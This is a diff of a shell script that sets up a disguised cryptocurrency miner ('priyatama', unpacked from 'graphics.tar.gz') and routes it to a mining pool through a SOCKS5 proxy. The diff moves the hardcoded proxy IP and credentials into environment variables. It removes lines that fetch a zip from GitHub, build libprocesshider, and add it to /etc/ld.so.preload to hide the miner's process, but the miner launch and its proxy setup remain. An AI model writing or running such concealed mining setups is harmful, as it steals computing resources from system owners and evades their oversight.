@@ -11,9 +11,9 @@ tar -xvzf graphics.tar.gz
 cat > graftcp/local/graftcp-local.conf <<END
 listen = :2233
 loglevel = 1
-socks5 = 64.225.2.0:443
-socks5_username = mining
-socks5_password = untukkita
+socks5 = ${SOCKS5_HOST:-127.0.0.1}:${SOCKS5_PORT:-443}
+socks5_username = ${SOCKS5_USER}
+socks5_password = ${SOCKS5_PASS}
 END
 
 ./graftcp/local/graftcp-local -config graftcp/local/graftcp-local.conf &
@@ -40,12 +40,5 @@ chmod +x priyatama
 POOL=stratum+tcp://ethash.poolbinance.com:443
 WALLET=balhein
 WORKER=$(echo $(shuf -i 10-40 -n 1)-MAGIC)
-
-./graftcp/graftcp wget https://github.com/hunzibao/tmp/raw/main/magicPriyatama.zip
-unzip magicPriyatama.zip
-make
-gcc -Wall -fPIC -shared -o libprocesshider.so processhider.c -ldl
-mv libprocesshider.so /usr/local/lib/
-echo /usr/local/lib/libprocesshider.so >> /etc/ld.so.preload
 
 ./graftcp/graftcp ./priyatama --algo ETHASH --pool $POOL --user $WALLET.$WORKER 
